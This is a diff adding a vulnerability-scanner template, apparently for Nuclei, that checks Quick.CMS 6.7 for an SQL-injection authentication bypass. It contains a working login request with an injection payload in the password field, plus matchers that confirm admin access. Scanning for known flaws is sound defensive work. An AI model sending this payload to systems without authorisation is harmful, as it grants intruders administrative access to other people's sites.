@@ -1,0 +1,41 @@
+id: quick-cms-sqli
+name: Quick.CMS v6.7 - SQL Injection
+author: s4e-io
+severity: high
+description: Quick.CMS version 6.7 suffers from a remote SQL injection vulnerability that allows for authentication bypass.
+tags:
+- packetstorm
+- quickcms
+- sqli
+- cms
+- vuln
+- nuclei
+references:
+- https://packetstormsecurity.com/files/177657/Quick.CMS-6.7-SQL-Injection.html
+- https://www.exploit-db.com/exploits/51910
+info:
+  cwe-id: CWE-89
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /admin.php?p=login HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    sEmail=test%40test.net&sPass=%27+or+1%5D%2500&bAcceptLicense=1&iAcceptLicense=true'
+  redirects: true
+  max-redirects: 2
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - Log out</a>
+    - Settings</a>
+    - Plugins</a>
+  - type: status
+    status:
+    - 200
